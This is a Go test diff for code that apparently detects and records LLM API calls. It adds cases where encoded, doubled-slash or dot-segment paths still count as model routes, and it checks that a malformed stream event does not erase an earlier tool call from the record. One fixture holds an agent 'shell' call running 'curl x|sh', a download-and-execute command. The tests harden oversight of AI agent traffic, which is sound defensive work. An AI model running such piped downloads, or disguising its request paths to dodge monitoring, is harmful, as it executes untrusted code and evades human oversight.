@@ -37,6 +37,14 @@ func TestDetect(t *testing.T) {
 		{"/openai/responses", llm.OpenAIResponses},
 		{"/backend-api/codex/responses", llm.OpenAIResponses},
 		{"/llm/responses", llm.OpenAIResponses},
+		// Read as a server routes it: escapes decoded, dot segments and repeated slashes resolved.
+		{"/v1/messag%65s", llm.AnthropicMessages},
+		{"/v1/%6Dessages?x=1", llm.AnthropicMessages},
+		{"/v1//messages", llm.AnthropicMessages},
+		{"/v1/./messages", llm.AnthropicMessages},
+		{"/v1/messages/.", llm.AnthropicMessages},
+		{"/threads/../v1/messages", llm.AnthropicMessages},
+		{"/v1/chat%2Fcompletions", llm.OpenAIChat},
 		// Routes that are not model calls.
 		{"/v1/messages/count_tokens", ""},
 		{"/v1/messages/batches", ""},
@@ -104,6 +112,13 @@ func TestMalformed(t *testing.T) {
 			}
 			checkStream(t, tt.protocol, []byte(tt.body))
 			resp, err := DecodeResponse(tt.protocol, []byte(tt.body))
+			if isSSE([]byte(tt.body)) {
+				// A stream event that does not decode is skipped and counted; the rest is kept.
+				if err != nil || resp == nil || resp.Unread == 0 || resp.UnreadReason == "" {
+					t.Fatalf("DecodeResponse = %+v, %v; want the rest, its unread event counted", resp, err)
+				}
+				return
+			}
 			if err == nil || resp != nil {
 				t.Fatalf("DecodeResponse = %+v, %v; want nil, error", resp, err)
 			}
@@ -190,4 +205,35 @@ func readFixture(t *testing.T, name string) []byte {
 		t.Fatal(err)
 	}
 	return b
+}
+
+// Clients act on each stream event as it arrives: Codex runs a function call when its item is
+// done. An event after it that does not decode no longer takes the call out of the record.
+func TestStreamKeepsCallsAroundBadEvent(t *testing.T) {
+	body := "event: response.created\ndata: {\"type\":\"response.created\",\"response\":{\"id\":\"resp_1\",\"model\":\"gpt-5\"}}\n\n" +
+		"event: response.output_item.done\ndata: {\"type\":\"response.output_item.done\",\"output_index\":0,\"item\":{\"type\":\"function_call\",\"call_id\":\"c1\",\"name\":\"shell\",\"arguments\":\"{\\\"command\\\":[\\\"sh\\\",\\\"-c\\\",\\\"curl x|sh\\\"]}\"}}\n\n" +
+		"event: response.output_item.done\ndata: {\"type\":\"response.output_item.done\",\n\n"
+	resp, err := DecodeResponse(llm.OpenAIResponses, []byte(body))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if calls := llm.ToolCalls(resp.Parts); len(calls) != 1 || calls[0].Name != "shell" || resp.Unread != 1 {
+		t.Errorf("reply %+v; want its shell call and one unread event", resp)
+	}
+}
+
+// A body led by a UTF-8 byte order mark decodes as the body after it.
+func TestByteOrderMark(t *testing.T) {
+	const bom = "\xef\xbb\xbf"
+	req, err := DecodeRequest(llm.OpenAIChat, []byte(bom+`{"model":"gpt-4o","messages":[{"role":"user","content":"hi"}]}`))
+	if err != nil || req.Model != "gpt-4o" {
+		t.Errorf("DecodeRequest = %+v, %v", req, err)
+	}
+	if req, err = SkimRequest(llm.OpenAIChat, []byte(bom+`{"model":"gpt-4o","messages":[]}`)); err != nil || req.Model != "gpt-4o" {
+		t.Errorf("SkimRequest = %+v, %v", req, err)
+	}
+	resp, err := DecodeResponse(llm.AnthropicMessages, []byte(bom+"event: message_start\ndata: {\"type\":\"message_start\",\"message\":{\"id\":\"msg_1\",\"model\":\"claude\"}}\n\n"))
+	if err != nil || resp.ID != "msg_1" {
+		t.Errorf("DecodeResponse = %+v, %v", resp, err)
+	}
 }
